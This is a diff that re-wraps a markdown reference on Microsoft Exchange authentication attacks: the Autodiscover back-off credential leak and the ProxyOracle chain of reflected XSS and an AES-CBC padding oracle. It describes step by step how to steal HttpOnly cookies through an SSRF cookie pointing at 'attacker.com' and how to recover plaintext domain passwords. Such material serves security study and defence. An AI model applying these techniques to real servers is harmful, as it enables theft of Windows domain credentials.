@@ -1,6 +1,8 @@
 # Microsoft Exchange Authentication Attacks
 
-Two classes: Autodiscover back-off credential leak (passive, protocol design flaw) and ProxyOracle (reflected XSS + AES-CBC padding oracle → recover plaintext passwords from OWA cookies).
+Two classes: Autodiscover back-off credential leak (passive, protocol design
+flaw) and ProxyOracle (reflected XSS + AES-CBC padding oracle → recover
+plaintext passwords from OWA cookies).
 
 ---
 
@@ -11,15 +13,21 @@ Status: Not fully fixed — mitigations available
 
 ### Overview
 
-Back-off algorithm strips subdomains progressively. `user@company.example.com`: tries `autodiscover.company.example.com` → `autodiscover.example.com` → `autodiscover.com` — sending Windows domain credentials to whoever controls TLD domain. Register `autodiscover.{TLD}`, run HTTPS listener → credentials arrive w/o single attack packet to target.
+Back-off algorithm strips subdomains progressively. `user@company.example.com`:
+tries `autodiscover.company.example.com` → `autodiscover.example.com` →
+`autodiscover.com` — sending Windows domain credentials to whoever controls TLD
+domain. Register `autodiscover.{TLD}`, run HTTPS listener → credentials arrive
+w/o single attack packet to target.
 
 ### Autodiscover Back-Off Algorithm
 
 1. Parse email: `user@company.example.com`
 2. Try: `https://autodiscover.company.example.com/autodiscover/autodiscover.xml`
 3. Fail → try: `https://autodiscover.example.com/autodiscover/autodiscover.xml`
-4. Fail → try: `https://autodiscover.com/autodiscover/autodiscover.xml` **(CREDENTIAL LEAK)**
-5. Many clients send pre-authenticated requests — `Authorization` header populated before server responds
+4. Fail → try: `https://autodiscover.com/autodiscover/autodiscover.xml`
+   **(CREDENTIAL LEAK)**
+5. Many clients send pre-authenticated requests — `Authorization` header
+   populated before server responds
 
 ### "Ol' Switcheroo" Downgrade Attack
 
@@ -79,10 +87,14 @@ curl -v https://autodiscover.target.example.com/autodiscover/autodiscover.xml
 
 ### Notes
 
-- Protocol design flaw — affects all Exchange-compatible clients implementing standard back-off
-- Passive attack: no packets sent to target; credentials arrive at attacker's server
-- Captured creds = Windows domain credentials (AD, VPN, RDP, all AD-integrated services)
-- Mitigation: block `autodiscover.{TLD}` at firewall/DNS, disable Basic Auth on Exchange, enforce NTLM/OAuth/Kerberos
+- Protocol design flaw — affects all Exchange-compatible clients implementing
+  standard back-off
+- Passive attack: no packets sent to target; credentials arrive at attacker's
+  server
+- Captured creds = Windows domain credentials (AD, VPN, RDP, all AD-integrated
+  services)
+- Mitigation: block `autodiscover.{TLD}` at firewall/DNS, disable Basic Auth on
+  Exchange, enforce NTLM/OAuth/Kerberos
 
 ---
 
@@ -90,13 +102,19 @@ curl -v https://autodiscover.target.example.com/autodiscover/autodiscover.xml
 
 CVE: CVE-2021-31196 (Padding Oracle) + CVE-2021-31195 (Reflected XSS)
 Fixed: Microsoft Exchange July 2021 Cumulative Updates
-Part of: Orange Tsai's Exchange attack surface series (ProxyLogon, ProxyOracle, ProxyShell)
+Part of: Orange Tsai's Exchange attack surface series (ProxyLogon, ProxyOracle,
+ProxyShell)
 
 ### Overview
 
-OWA FBA stores username+password in encrypted cookies (`cadata`, `cadataKey`, `cadataIV`). Decryption logic leaks padding oracle: `CryptographicException` → `reason=0`; valid padding + failed auth → `reason=2` → block-by-block plaintext recovery w/o AES key.
+OWA FBA stores username+password in encrypted cookies (`cadata`, `cadataKey`,
+`cadataIV`). Decryption logic leaks padding oracle: `CryptographicException` →
+`reason=0`; valid padding + failed auth → `reason=2` → block-by-block plaintext
+recovery w/o AES key.
 
-HttpOnly cookie theft via XSS in `/owa/auth/frowny.aspx` chained with ProxyLogon SSRF cookie trick — front-end proxies victim requests through attacker server → all headers including HttpOnly cookies captured. One-click.
+HttpOnly cookie theft via XSS in `/owa/auth/frowny.aspx` chained with ProxyLogon
+SSRF cookie trick — front-end proxies victim requests through attacker server →
+all headers including HttpOnly cookies captured. One-click.
 
 ### FBA Cookie Encryption Structure
 
@@ -110,7 +128,8 @@ cadataTTL = AES_CBC(cadataKey, cadataIV).Encrypt(@timestamp)
 cadata    = AES_CBC(cadataKey, cadataIV).Encrypt(@blob)
 ```
 
-IV and KEY RSA-encrypted with server's SSL private key — cannot decrypt directly. But AES-CBC padding oracle doesn't require key.
+IV and KEY RSA-encrypted with server's SSL private key — cannot decrypt
+directly. But AES-CBC padding oracle doesn't require key.
 
 ### CVE-2021-31196: Padding Oracle in FBA Cookie Decryption
 
@@ -130,7 +149,10 @@ Oracle signal:
 - **`reason=0`** → padding error (bad ciphertext modification)
 - **`reason=2`** → valid padding (correct padding, credentials don't match)
 
-**UTF-16 note:** C# uses UTF-16. First 12 bytes of `cadata` plaintext always `B\x00a\x00s\x00i\x00c\x00 \x00` ("Basic " in UTF-16). First AES block (16 bytes) can't be fully recovered via XOR → first 1.5 chars of username irrecoverable.
+**UTF-16 note:** C# uses UTF-16. First 12 bytes of `cadata` plaintext always
+`B\x00a\x00s\x00i\x00c\x00 \x00` ("Basic " in UTF-16). First AES block (16
+bytes) can't be fully recovered via XOR → first 1.5 chars of username
+irrecoverable.
 
 ### CVE-2021-31195: Reflected XSS in frowny.aspx
 
@@ -145,9 +167,11 @@ https://exchange.target.example.com/owa/auth/frowny.aspx
 
 ### HttpOnly Cookie Bypass via SSRF Proxying
 
-FBA cookies marked HttpOnly → JS can't read directly. Bypass reuses ProxyLogon SSRF (CVE-2021-26855):
+FBA cookies marked HttpOnly → JS can't read directly. Bypass reuses ProxyLogon
+SSRF (CVE-2021-26855):
 
-1. XSS injects SSRF cookie `X-AnonResource-Backend=attacker.com` into victim's browser
+1. XSS injects SSRF cookie `X-AnonResource-Backend=attacker.com` into victim's
+   browser
 2. Exchange front-end proxies victim's subsequent requests to `attacker.com`
 3. Attacker receives all HTTP headers — **including HttpOnly cookies**
 4. Capture `cadata`, `cadataKey`, `cadataIV`, `cadataTTL`, `cadataSig`
@@ -181,7 +205,8 @@ curl -s -o /dev/null -w "%{redirect_url}" \
 
 **Step 4: Recover plaintext password**
 
-Decrypted `cadata` contains `Basic <base64(username:password)>` in UTF-16. Decode to recover plaintext Windows domain password.
+Decrypted `cadata` contains `Basic <base64(username:password)>` in UTF-16.
+Decode to recover plaintext Windows domain password.
 
 ### Reconnaissance
 
@@ -200,8 +225,11 @@ curl -v -X POST "https://target.example.com/owa/auth.owa" \
 
 ### Notes
 
-- One-click attack — recovers plaintext Windows domain password valid for AD, VPN, RDP
+- One-click attack — recovers plaintext Windows domain password valid for AD,
+  VPN, RDP
 - Padding oracle runs offline after initial cookie capture
-- First 1.5 bytes of username irrecoverable (RSA-encrypted unknown IV covers first AES block)
+- First 1.5 bytes of username irrecoverable (RSA-encrypted unknown IV covers
+  first AES block)
 - SSRF cookie technique reuses ProxyLogon primitive (CVE-2021-26855)
-- Related Exchange surface: ProxyLogon (CVE-2021-26855/27065), ProxyShell (CVE-2021-34473/34523/31207), ProxyToken (CVE-2021-33766)
+- Related Exchange surface: ProxyLogon (CVE-2021-26855/27065), ProxyShell
+  (CVE-2021-34473/34523/31207), ProxyToken (CVE-2021-33766)
